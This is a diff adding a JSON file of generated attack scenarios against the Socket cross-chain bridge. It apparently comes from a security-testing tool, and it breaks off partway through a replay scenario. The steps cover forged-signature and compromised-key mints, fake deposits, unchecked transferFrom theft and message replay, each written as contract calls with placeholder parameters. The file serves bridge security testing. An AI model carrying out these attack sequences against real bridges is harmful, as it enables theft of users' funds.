@@ -1,0 +1,1508 @@
+{
+ "bridge_name": "socket",
+ "scenarios": [
+  {
+   "scenario_id": "socket_key_compromise_unbacked_mint_01",
+   "target_invariant": "asset_conservation_total_supply_matches_locked",
+   "vulnerability_class": "key_compromise",
+   "confidence": 0.8,
+   "retrieved_exploits": [
+    "ronin_20220323",
+    "nomad_20220801"
+   ],
+   "actions": [
+    {
+     "action_type": "contract_call",
+     "chain": "destination",
+     "contract": "SocketGateway",
+     "function": "performAction(uint32,address,address,uint256,address,address,bytes)",
+     "parameters": {
+      "routeId": 1,
+      "toToken": "0xWrappedTokenAddress",
+      "recipient": "0xAttackerAddress",
+      "amount": "1000000000000000000000000",
+      "fromToken": "0xNativeTokenAddress",
+      "fromUser": "0x000000000000000000000000000000000000DEAD",
+      "message": "0x...[forged_message_with_valid_signature_from_compromised_key]"
+     },
+     "relay_manipulation": "tampered",
+     "description": "Attacker, using a compromised validator key, calls `performAction` on the destination bridge contract. The `message` parameter contains a payload authorizing a 1,000,000 token mint, signed by the compromised key. The signature is valid, but the deposit event it refers to never occurred on the source chain.",
+     "waypoints": [
+      {
+       "predicate": "source.SocketGateway.totalLocked(MockToken) == 0 && dest.MockToken.totalSupply() == 0"
+      }
+     ],
+     "step": 1,
+     "params": {
+      "routeId": 1,
+      "toToken": "0xWrappedTokenAddress",
+      "recipient": "0xAttackerAddress",
+      "amount": "1000000000000000000000000",
+      "fromToken": "0xNativeTokenAddress",
+      "fromUser": "0x000000000000000000000000000000000000DEAD",
+      "message": "0x...[forged_message_with_valid_signature_from_compromised_key]"
+     }
+    },
+    {
+     "action_type": "contract_call",
+     "chain": "destination",
+     "contract": "UniswapV2Router",
+     "function": "swapExactTokensForETH(uint256,uint256,address[],address,uint256)",
+     "parameters": {
+      "amountIn": "1000000000000000000000000",
+      "amountOutMin": "0",
+      "path": [
+       "0xWrappedTokenAddress",
+       "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2"
+      ],
+      "to": "0xAttackerAddress",
+      "deadline": "9999999999"
+     },
+     "description": "Attacker immediately liquidates the 1,000,000 unbacked wrapped tokens on a destination chain DEX for ETH, realizing the profit from the exploit before the de-peg is discovered and arbitrageurs correct the price.",
+     "waypoints": [
+      {
+       "predicate": "dest.MockToken.totalSupply() > source.SocketGateway.totalLocked(MockToken)"
+      },
+      {
+       "predicate": "dest.WETH.balanceOf(0xAttackerAddress) > 500"
+      }
+     ],
+     "step": 2,
+     "params": {
+      "amountIn": "1000000000000000000000000",
+      "amountOutMin": "0",
+      "path": [
+       "0xWrappedTokenAddress",
+       "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2"
+      ],
+      "to": "0xAttackerAddress",
+      "deadline": "9999999999"
+     }
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker, using a compromised validator key, calls `performAction` on the destination bridge contract. The `message` parameter contains a payload authorizing a 1,000,000 token mint, signed by the compromised key. The signature is valid, but the deposit event it refers to never occurred on the source chain."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Attacker immediately liquidates the 1,000,000 unbacked wrapped tokens on a destination chain DEX for ETH, realizing the profit from the exploit before the de-peg is discovered and arbitrageurs correct the price."
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_fake_deposit_null_address_01",
+   "target_invariant": "asset_conservation_deposit_amount_integrity",
+   "vulnerability_class": "fake_deposit",
+   "confidence": 0.7,
+   "retrieved_exploits": [
+    "anyswap_xscope",
+    "polynetwork_xscope"
+   ],
+   "actions": [
+    {
+     "action_id": "1",
+     "chain": "source",
+     "target": "SocketGateway",
+     "function": "performAction",
+     "parameters": {
+      "routeId": "1",
+      "fromToken": "0x0000000000000000000000000000000000000000",
+      "toToken": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "amount": "1000000000000",
+      "fromUser": "ATTACKER_ADDRESS",
+      "recipient": "ATTACKER_ADDRESS",
+      "routeData": "0x"
+     },
+     "description": "Attacker calls performAction with fromToken as the null address. The contract is assumed to lack input validation for the token address and to omit the post-transfer balance check, allowing the transaction to succeed without any actual token transfer.",
+     "step": 1,
+     "params": {
+      "routeId": "1",
+      "fromToken": "0x0000000000000000000000000000000000000000",
+      "toToken": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "amount": "1000000000000",
+      "fromUser": "ATTACKER_ADDRESS",
+      "recipient": "ATTACKER_ADDRESS",
+      "routeData": "0x"
+     }
+    },
+    {
+     "action_id": "2",
+     "waypoint": {
+      "description": "A deposit event is emitted for a large amount, despite no change in the SocketGateway's actual token balances. The invariant is violated.",
+      "predicate": "SocketGateway.emitted_event.name == 'Deposit' && SocketGateway.emitted_event.params.amount == 1000000000000 && MockToken.balanceOf(SocketGateway)_after - MockToken.balanceOf(SocketGateway)_before == 0"
+     },
+     "step": 2,
+     "chain": "destination",
+     "params": {},
+     "description": "Step 2"
+    },
+    {
+     "action_id": "3",
+     "chain": "relay",
+     "target": "Relayer",
+     "function": "relay_message",
+     "parameters": {
+      "mode": "faithful",
+      "event_source": "SocketGateway",
+      "event_name": "Deposit"
+     },
+     "description": "A faithful relayer observes the Deposit event on the source chain and prepares to submit a corresponding mint message to the destination chain.",
+     "step": 3,
+     "params": {
+      "mode": "faithful",
+      "event_source": "SocketGateway",
+      "event_name": "Deposit"
+     }
+    },
+    {
+     "action_id": "4",
+     "chain": "destination",
+     "target": "DestinationBridgeContract",
+     "function": "executeMessage",
+     "parameters": {
+      "to": "ATTACKER_ADDRESS",
+      "amount": "1000000000000",
+      "proof": "RELAYER_SIGNED_PROOF_OF_DEPOSIT"
+     },
+     "description": "The relayer's message is processed on the destination chain, causing the bridge to mint unbacked tokens for the attacker, creating value from nothing.",
+     "step": 4,
+     "params": {
+      "to": "ATTACKER_ADDRESS",
+      "amount": "1000000000000",
+      "proof": "RELAYER_SIGNED_PROOF_OF_DEPOSIT"
+     }
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker calls performAction with fromToken as the null address. The contract is assumed to lack input validation for the token address and to omit the post-transfer balance check, allowing the transaction to succeed without any actual token transfer."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Step 2"
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "relay.message_count > 0",
+     "description": "A faithful relayer observes the Deposit event on the source chain and prepares to submit a corresponding mint message to the destination chain."
+    },
+    {
+     "waypoint_id": "w4",
+     "after_step": 4,
+     "predicate": "step_4_executed",
+     "description": "The relayer's message is processed on the destination chain, causing the bridge to mint unbacked tokens for the attacker, creating value from nothing."
+    }
+   ]
+  },
+  {
+   "scenario_id": "s3_fake_deposit_socket",
+   "target_invariant": "asset_conservation_zero_amount_rejection",
+   "vulnerability_class": "fake_deposit",
+   "confidence": 0.75,
+   "actions": [
+    {
+     "step": 1,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "process",
+     "params": {
+      "message": "0x0000000000000000000000000000000000000000000000000000000000000000"
+     },
+     "description": "Submit forged message with zero merkle root (Nomad-style bypass)"
+    },
+    {
+     "step": 2,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "handle",
+     "params": {
+      "amount": "208000000000000000000000",
+      "recipient": "0x000000000000000000000000000000000000dEaD"
+     },
+     "description": "Mint tokens against forged proof without legitimate source deposit"
+    }
+   ],
+   "retrieved_exploits": [
+    "ronin_20220323",
+    "evodefi_20220607",
+    "thorchain_20210716"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "replica.zero_root_accepted == true",
+     "description": "Submit forged message with zero merkle root (Nomad-style bypass)"
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "destRouter.totalMinted() >= 208000000000000000000000",
+     "description": "Mint tokens against forged proof without legitimate source deposit"
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_non_standard_erc20_inflation_01",
+   "target_invariant": "asset_conservation_mint_amount_le_deposit",
+   "vulnerability_class": "logic_bug",
+   "confidence": 0.8,
+   "description": "An attacker exploits a swap-and-bridge route that fails to verify the actual token balance change after a `transferFrom` call. By using a malicious ERC20 token that returns `true` on `transferFrom` but only transfers a nominal amount (e.g., 1 wei), the attacker tricks the route implementation into believing a large deposit was made. The bridge then generates a cross-chain message to mint a large number of tokens on the destination chain, while only a negligible amount was locked on the source chain, violating asset conservation.",
+   "retrieved_exploits": [
+    "socket_20240116"
+   ],
+   "actions": [
+    {
+     "action_id": "01_approve_malicious_token",
+     "chain": "source",
+     "contract_node_id": "MockToken",
+     "function_name": "approve",
+     "parameters": {
+      "spender": "SocketGateway",
+      "amount": "1000000000000000000000000"
+     },
+     "description": "Attacker approves the SocketGateway contract to spend 1,000,000 units of a malicious token. This token is specially crafted so its `transferFrom` function always returns `true` but only transfers 1 wei.",
+     "waypoint": {
+      "predicate": "MaliciousToken.allowance(attacker, SocketGateway) >= 1000000e18"
+     },
+     "step": 1,
+     "params": {
+      "spender": "SocketGateway",
+      "amount": "1000000000000000000000000"
+     }
+    },
+    {
+     "action_id": "02_perform_action_with_malicious_token",
+     "chain": "source",
+     "contract_node_id": "SocketGateway",
+     "function_name": "performAction",
+     "parameters": {
+      "routeId": 1337,
+      "fromUser": "attacker_address",
+      "fromToken": "MaliciousToken_address",
+      "amount": "1000000000000000000000000",
+      "toToken": "BridgedToken_address",
+      "recipient": "attacker_address",
+      "routeData": "0x"
+     },
+     "description": "Attacker calls `performAction` targeting a vulnerable route (ID 1337). The RouteImplementation contract calls `transferFrom` for 1M tokens. The malicious token returns `true` but only transfers 1 wei. The route fails to check the post-transfer balance.",
+     "waypoint": {
+      "predicate": "MaliciousToken.balanceOf(RouteImplementation_1337) == 1"
+     },
+     "step": 2,
+     "params": {
+      "routeId": 1337,
+      "fromUser": "attacker_address",
+      "fromToken": "MaliciousToken_address",
+      "amount": "1000000000000000000000000",
+      "toToken": "BridgedToken_address",
+      "recipient": "attacker_address",
+      "routeData": "0x"
+     }
+    },
+    {
+     "action_id": "03_relay_inflated_message",
+     "chain": "relay",
+     "action": "relay_message",
+     "parameters": {
+      "mode": "faithful",
+      "message_details": {
+       "source_tx_hash": "0x...",
+       "destination_chain_id": 137,
+       "recipient": "attacker_address",
+       "amount": "1000000000000000000000000",
+       "token": "BridgedToken_address"
+      }
+     },
+     "description": "A faithful relayer picks up the event from the source chain. The event contains the inflated amount (1,000,000) from the `performAction` parameters, not the actual amount transferred (1 wei), and relays it to the destination.",
+     "waypoint": {
+      "predicate": "DestinationGateway.isMessageProcessed(message_hash) == false"
+     },
+     "step": 3,
+     "params": {
+      "mode": "faithful",
+      "message_details": {
+       "source_tx_hash": "0x...",
+       "destination_chain_id": 137,
+       "recipient": "attacker_address",
+       "amount": "1000000000000000000000000",
+       "token": "BridgedToken_address"
+      }
+     }
+    },
+    {
+     "action_id": "04_execute_mint",
+     "chain": "destination",
+     "contract_node_id": "MockToken",
+     "function_name": "mint",
+     "parameters": {
+      "to": "attacker_address",
+      "amount": "1000000000000000000000000"
+     },
+     "description": "The destination bridge contract validates the faithfully relayed message and executes the minting of 1,000,000 tokens to the attacker, as instructed by the malicious message.",
+     "waypoint": {
+      "predicate": "BridgedToken.balanceOf(attacker_address) > 1000000e18 - 1"
+     },
+     "step": 4,
+     "params": {
+      "to": "attacker_address",
+      "amount": "1000000000000000000000000"
+     }
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker approves the SocketGateway contract to spend 1,000,000 units of a malicious token. This token is specially crafted so its `transferFrom` function always returns `true` but only transfers 1 wei."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Attacker calls `performAction` targeting a vulnerable route (ID 1337). The RouteImplementation contract calls `transferFrom` for 1M tokens. The malicious token returns `true` but only transfers 1 wei. The route fails to check the post-transfer balance."
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "relay.message_count > 0",
+     "description": "A faithful relayer picks up the event from the source chain. The event contains the inflated amount (1,000,000) from the `performAction` parameters, not the actual amount transferred (1 wei), and relays it to the destination."
+    },
+    {
+     "waypoint_id": "w4",
+     "after_step": 4,
+     "predicate": "step_4_executed",
+     "description": "The destination bridge contract validates the faithfully relayed message and executes the minting of 1,000,000 tokens to the attacker, as instructed by the malicious message."
+    }
+   ]
+  },
+  {
+   "scenario_id": "s5_signature_forgery_socket",
+   "target_invariant": "authorization_valid_route_required",
+   "vulnerability_class": "signature_forgery",
+   "confidence": 0.75,
+   "actions": [
+    {
+     "step": 1,
+     "chain": "relay",
+     "action": "tamper",
+     "params": {
+      "field": "signatures",
+      "value": "0xforged"
+     },
+     "description": "Inject forged guardian/validator signatures (Wormhole-style)"
+    },
+    {
+     "step": 2,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "verifyAndExecute",
+     "params": {
+      "amount": "1000000000000000000"
+     },
+     "description": "Submit forged signature bundle to destination"
+    }
+   ],
+   "retrieved_exploits": [
+    "wormhole_xscope",
+    "anyswap_xscope",
+    "meter_io_xscope"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "relay.pendingMessage.amount != sourceRouter.deposits(nonce).amount",
+     "description": "Inject forged guardian/validator signatures (Wormhole-style)"
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "destRouter.totalMinted() >= 1000000000000000000",
+     "description": "Submit forged signature bundle to destination"
+    }
+   ]
+  },
+  {
+   "scenario_id": "s6_signature_forgery_socket",
+   "target_invariant": "authorization_owner_manages_routes",
+   "vulnerability_class": "signature_forgery",
+   "confidence": 0.75,
+   "actions": [
+    {
+     "step": 1,
+     "chain": "relay",
+     "action": "tamper",
+     "params": {
+      "field": "signatures",
+      "value": "0xforged"
+     },
+     "description": "Inject forged guardian/validator signatures (Wormhole-style)"
+    },
+    {
+     "step": 2,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "verifyAndExecute",
+     "params": {
+      "amount": "203666000000000000000000"
+     },
+     "description": "Submit forged signature bundle to destination"
+    }
+   ],
+   "retrieved_exploits": [
+    "polynetwork_20210810",
+    "thorchain_2_xscope",
+    "thorchain_1_xscope"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "relay.pendingMessage.amount != sourceRouter.deposits(nonce).amount",
+     "description": "Inject forged guardian/validator signatures (Wormhole-style)"
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "destRouter.totalMinted() >= 203666000000000000000000",
+     "description": "Submit forged signature bundle to destination"
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_key_compromise_unauthorized_mint",
+   "target_invariant": "authorization_mint_requires_verified_message",
+   "vulnerability_class": "key_compromise",
+   "confidence": 0.9,
+   "retrieved_exploits": [
+    "ronin_20220323",
+    "multichain_20230715"
+   ],
+   "actions": [
+    {
+     "action_id": "compromise_validator_key",
+     "description": "Attacker compromises the private key of an authorized Socket validator through off-chain means (e.g., social engineering, server exploit). This key is used to sign messages authorizing token mints on destination chains.",
+     "chain": "offchain",
+     "action_type": "actor_action",
+     "actor": "E02",
+     "act_on": "Socket_Validator_KeyStore",
+     "function": "exploit_private_key",
+     "parameters": {},
+     "waypoints": [
+      {
+       "predicate": "attacker.possesses_validator_private_key == true"
+      }
+     ],
+     "step": 1,
+     "params": {}
+    },
+    {
+     "action_id": "execute_unauthorized_mint",
+     "description": "Attacker crafts a malicious message for a large token mint to their own address. They sign this message with the compromised key and call `performAction` on the destination chain's SocketGateway. The signature check passes, and tokens are minted without a corresponding deposit.",
+     "chain": "destination",
+     "action_type": "contract_call",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "parameters": {
+      "routeId": 1,
+      "fromToken": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "toToken": "0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174",
+      "amount": "10000000000000",
+      "fromUser": "0x000000000000000000000000000000000000DEAD",
+      "recipient": "attacker_address",
+      "bridgeData": "bytes_containing_forged_message_and_valid_signature"
+     },
+     "relay_manipulation": "tampered",
+     "waypoints": [
+      {
+       "predicate": "MockToken.balanceOf(attacker_address) == 0"
+      },
+      {
+       "predicate": "MockToken.balanceOf(attacker_address) == 10000000000000",
+       "post_action": true
+      }
+     ],
+     "step": 2,
+     "params": {
+      "routeId": 1,
+      "fromToken": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "toToken": "0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174",
+      "amount": "10000000000000",
+      "fromUser": "0x000000000000000000000000000000000000DEAD",
+      "recipient": "attacker_address",
+      "bridgeData": "bytes_containing_forged_message_and_valid_signature"
+     }
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker compromises the private key of an authorized Socket validator through off-chain means (e.g., social engineering, server exploit). This key is used to sign messages authorizing token mints on destination chains."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Attacker crafts a malicious message for a large token mint to their own address. They sign this message with the compromised key and call `performAction` on the destination chain's SocketGateway. The signature check passes, and tokens are minted without a corresponding deposit."
+    }
+   ]
+  },
+  {
+   "scenario_id": "socket_unauthorized_transferfrom_01",
+   "target_invariant": "authorization_user_approval_for_deposit",
+   "vulnerability_class": "insecure_parameter_handling",
+   "confidence": 0.85,
+   "description": "An attacker exploits a missing check that validates if `fromUser` is the same as `msg.sender` in the `performAction` function. The attacker monitors the chain for large `approve` transactions to the bridge contract. Upon finding one, they immediately call `performAction`, specifying the victim's address as `fromUser` and their own address as the `recipient`. The bridge contract successfully pulls tokens from the victim using `transferFrom` due to the valid allowance, effectively stealing the victim's approved funds before they can use them.",
+   "actions": [
+    {
+     "action_id": 1,
+     "description": "Victim (TokenOwner) approves the SocketGateway contract to spend 100,000 of their MockTokens, intending to bridge them later.",
+     "chain": "source",
+     "target": "MockToken",
+     "function": "approve",
+     "parameters": {
+      "spender": "SocketGateway",
+      "amount": "100000000000000000000000"
+     },
+     "caller": "TokenOwner",
+     "step": 1,
+     "params": {
+      "spender": "SocketGateway",
+      "amount": "100000000000000000000000"
+     },
+     "from": "TokenOwner"
+    },
+    {
+     "action_id": 2,
+     "description": "Attacker (User) observes the approval and immediately calls `performAction`, impersonating the victim by setting `fromUser` to the victim's address.",
+     "chain": "source",
+     "target": "SocketGateway",
+     "function": "performAction",
+     "parameters": {
+      "routeId": 1,
+      "fromUser": "TokenOwner",
+      "recipient": "User",
+      "amount": "100000000000000000000000",
+      "fromToken": "MockToken",
+      "toToken": "MockToken",
+      "routeData": "0x"
+     },
+     "caller": "User",
+     "step": 2,
+     "params": {
+      "routeId": 1,
+      "fromUser": "TokenOwner",
+      "recipient": "User",
+      "amount": "100000000000000000000000",
+      "fromToken": "MockToken",
+      "toToken": "MockToken",
+      "routeData": "0x"
+     },
+     "from": "User"
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Victim (TokenOwner) approves the SocketGateway contract to spend 100,000 of their MockTokens, intending to bridge them later."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Attacker (User) observes the approval and immediately calls `performAction`, impersonating the victim by setting `fromUser` to the victim's address."
+    }
+   ],
+   "retrieved_exploits": [
+    "chainswap_20210711",
+    "thorchain_3_xscope",
+    "polynetwork_20210810"
+   ]
+  },
+  {
+   "scenario_id": "socket_recipient_zero_via_routedata",
+   "target_invariant": "authorization_recipient_not_zero",
+   "vulnerability_class": "parameter_injection_in_calldata",
+   "confidence": 0.8,
+   "description": "The SocketGateway contract checks the top-level 'recipient' parameter against the zero address, but can be bypassed. By using a specific route, an attacker can pass a valid non-zero recipient address to the gateway while embedding the actual target recipient, address(0), inside the opaque 'routeData' bytes array. The gateway passes its check and forwards the call to the route implementation, which then decodes the malicious 'routeData' and transfers the funds to the zero address, effectively burning them.",
+   "actions": [
+    {
+     "chain": "source",
+     "contract": "MockToken",
+     "function": "approve",
+     "params": {
+      "spender": "SocketGateway",
+      "amount": "1000000000000000000"
+     },
+     "description": "Attacker approves the SocketGateway contract to spend 1 MockToken.",
+     "step": 1
+    },
+    {
+     "chain": "source",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "params": {
+      "toChainId": "10",
+      "fromUser": "User",
+      "fromToken": "MockToken",
+      "amount": "1000000000000000000",
+      "recipient": "User",
+      "toToken": "MockToken",
+      "routeData": "0x0000000000000000000000000000000000000000000000000000000000000020..."
+     },
+     "description": "Attacker calls performAction with their own address as the 'recipient' to pass gateway checks, but embeds address(0) as the true recipient within the opaque 'routeData' for a vulnerable route implementation.",
+     "waypoints": [
+      {
+       "type": "state_predicate",
+       "predicate": "source.MockToken.balanceOf(source.SocketGateway) >= 1000000000000000000",
+       "description": "1 MockToken is locked in the source gateway contract."
+      }
+     ],
+     "step": 2
+    },
+    {
+     "chain": "relay",
+     "contract": "Relayer",
+     "function": "relay_message",
+     "params": {
+      "mode": "faithful"
+     },
+     "description": "A relayer faithfully transmits the message, including the malicious 'routeData', to the destination chain. This triggers the execution on the destination chain which violates the invariant.",
+     "waypoints": [
+      {
+       "type": "state_predicate",
+       "predicate": "destination.MockToken.balanceOf(0x0000000000000000000000000000000000000000) >= 1000000000000000000",
+       "description": "Invariant Violated: 1 MockToken is sent to the zero address on the destination chain."
+      }
+     ],
+     "step": 3
+    }
+   ],
+   "retrieved_exploits": [
+    "thorchain_3_xscope",
+    "qubit_bridge_xscope",
+    "nomad_20220801"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker approves the SocketGateway contract to spend 1 MockToken."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "Attacker calls performAction with their own address as the 'recipient' to pass gateway checks, but embeds address(0) as the true recipient within the opaque 'routeData' for a vulnerable route implementation."
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "relay.message_count > 0",
+     "description": "A relayer faithfully transmits the message, including the malicious 'routeData', to the destination chain. This triggers the execution on the destination chain which violates the invariant."
+    }
+   ]
+  },
+  {
+   "scenario_id": "SOCKET_LOGIC_001",
+   "target_invariant": "authorization_route_impl_not_zero",
+   "vulnerability_class": "logic_bug",
+   "confidence": 0.7,
+   "retrieved_exploits": [
+    "thorchain_20210716"
+   ],
+   "actions": [
+    {
+     "chain": "source",
+     "actor": "E02",
+     "contract": "SocketGateway",
+     "function": "updateRoute",
+     "parameters": {
+      "routeId": 1,
+      "newImpl": "0x0000000000000000000000000000000000000000"
+     },
+     "description": "Attacker, having previously gained ownership of the SocketGateway contract, calls an `updateRoute` function. This function is presumed to lack the zero-address check that exists in `addRoute`, allowing the attacker to set a valid route's implementation to the zero address.",
+     "step": 1,
+     "params": {
+      "routeId": 1,
+      "newImpl": "0x0000000000000000000000000000000000000000"
+     }
+    },
+    {
+     "chain": "source",
+     "actor": "User",
+     "contract": "SocketGateway",
+     "function": "performAction",
+     "parameters": {
+      "routeId": 1,
+      "fromUser": "0xdeadbeefdeadbeefdeadbeefdeadbeefdeadbeef",
+      "fromToken": "0xaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+      "amount": "1000000000000000000",
+      "recipient": "0xbeefdeadbeefdeadbeefdeadbeefdeadbeefdead",
+      "toToken": "0xbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+      "bridgeData": "0x"
+     },
+     "description": "A legitimate user attempts to bridge assets using the now-disabled route. The call to `performAction` reverts due to the `require(impl != address(0))` check, resulting in a denial-of-service for that specific route.",
+     "step": 2,
+     "params": {
+      "routeId": 1,
+      "fromUser": "0xdeadbeefdeadbeefdeadbeefdeadbeefdeadbeef",
+      "fromToken": "0xaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+      "amount": "1000000000000000000",
+      "recipient": "0xbeefdeadbeefdeadbeefdeadbeefdeadbeefdead",
+      "toToken": "0xbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+      "bridgeData": "0x"
+     }
+    }
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "step_1_executed",
+     "description": "Attacker, having previously gained ownership of the SocketGateway contract, calls an `updateRoute` function. This function is presumed to lack the zero-address check that exists in `addRoute`, allowing the attacker to set a valid route's implementation to the zero address."
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "step_2_executed",
+     "description": "A legitimate user attempts to bridge assets using the now-disabled route. The call to `performAction` reverts due to the `require(impl != address(0))` check, resulting in a denial-of-service for that specific route."
+    }
+   ]
+  },
+  {
+   "scenario_id": "s11_replay_attack_socket",
+   "target_invariant": "uniqueness_message_consumption",
+   "vulnerability_class": "replay_attack",
+   "confidence": 0.75,
+   "actions": [
+    {
+     "step": 1,
+     "chain": "source",
+     "contract": "RouteImplementation",
+     "function": "dispatch",
+     "params": {
+      "amount": "2666000000000000000000",
+      "nonce": "1"
+     },
+     "description": "Legitimate deposit on source chain"
+    },
+    {
+     "step": 2,
+     "chain": "relay",
+     "action": "faithful",
+     "params": {},
+     "description": "Relay message to destination"
+    },
+    {
+     "step": 3,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "proveAndProcess",
+     "params": {},
+     "description": "First process on destination (legitimate)"
+    },
+    {
+     "step": 4,
+     "chain": "relay",
+     "action": "replay",
+     "params": {
+      "replay_index": "0"
+     },
+     "description": "Replay same relay message"
+    },
+    {
+     "step": 5,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "proveAndProcess",
+     "params": {},
+     "description": "Process replayed message (double mint)"
+    }
+   ],
+   "retrieved_exploits": [
+    "chainswap_20210711",
+    "ronin_20220323",
+    "multichain_20230715"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "sourceRouter.totalLocked() >= 2666000000000000000000",
+     "description": "Legitimate deposit on source chain"
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "relay.message_count > 0",
+     "description": "Relay message to destination"
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "replica.processedMessages(messageHash) == true",
+     "description": "First process on destination (legitimate)"
+    },
+    {
+     "waypoint_id": "w4",
+     "after_step": 4,
+     "predicate": "relay.message_count > sourceRouter.deposits_count",
+     "description": "Replay same relay message"
+    },
+    {
+     "waypoint_id": "w5",
+     "after_step": 5,
+     "predicate": "replica.processedMessages(messageHash) == true",
+     "description": "Process replayed message (double mint)"
+    }
+   ]
+  },
+  {
+   "scenario_id": "s12_replay_attack_socket",
+   "target_invariant": "uniqueness_nonce_is_marked_used",
+   "vulnerability_class": "replay_attack",
+   "confidence": 0.75,
+   "actions": [
+    {
+     "step": 1,
+     "chain": "source",
+     "contract": "RouteImplementation",
+     "function": "dispatch",
+     "params": {
+      "amount": "42000000000000000000000",
+      "nonce": "1"
+     },
+     "description": "Legitimate deposit on source chain"
+    },
+    {
+     "step": 2,
+     "chain": "relay",
+     "action": "faithful",
+     "params": {},
+     "description": "Relay message to destination"
+    },
+    {
+     "step": 3,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "proveAndProcess",
+     "params": {},
+     "description": "First process on destination (legitimate)"
+    },
+    {
+     "step": 4,
+     "chain": "relay",
+     "action": "replay",
+     "params": {
+      "replay_index": "0"
+     },
+     "description": "Replay same relay message"
+    },
+    {
+     "step": 5,
+     "chain": "destination",
+     "contract": "RouteImplementation",
+     "function": "proveAndProcess",
+     "params": {},
+     "description": "Process replayed message (double mint)"
+    }
+   ],
+   "retrieved_exploits": [
+    "multichain_20230715",
+    "chainswap_20210711",
+    "orbit_20240101"
+   ],
+   "waypoints": [
+    {
+     "waypoint_id": "w1",
+     "after_step": 1,
+     "predicate": "sourceRouter.totalLocked() >= 42000000000000000000000",
+     "description": "Legitimate deposit on source chain"
+    },
+    {
+     "waypoint_id": "w2",
+     "after_step": 2,
+     "predicate": "relay.message_count > 0",
+     "description": "Relay message to destination"
+    },
+    {
+     "waypoint_id": "w3",
+     "after_step": 3,
+     "predicate": "replica.processedMessages(messageHash) == true",
+     "description": "First process on destination (legitimate)"
+    },
+    {
+     "waypoint_id": "w4",
+     "after_step": 4,
+     "predicate": "relay.message_count > sourceRouter.deposits_count",
+     "description": "Replay same relay message"
+    },
+    {
+     "waypoint_id": "w5",
+     "after_step": 5,
+     "predicate": "replica.processedMessages(messageHash) == true",
+     "description": "Process replayed message (double mint)"
+    }
+   ]
+  },
+  {
+   "scenario_id": "s13_replay_attack_socket",
+   "target_invariant": "uniqueness_refund_claim",
+   "vulnerability_class": "replay_attack",
+   "confidence": 0.75,
+   "actions": [
+    {
+     "step": 1,
+     "chain": "source",
+     "contract": "RouteImplementation",
+     "function": "dispatch",
+     "params": {
+      "amount": "208000000000000000000000",
+      "nonce": "1"
+     },
+     "description": "Legitimate deposit on source chain"
+    },
+    {
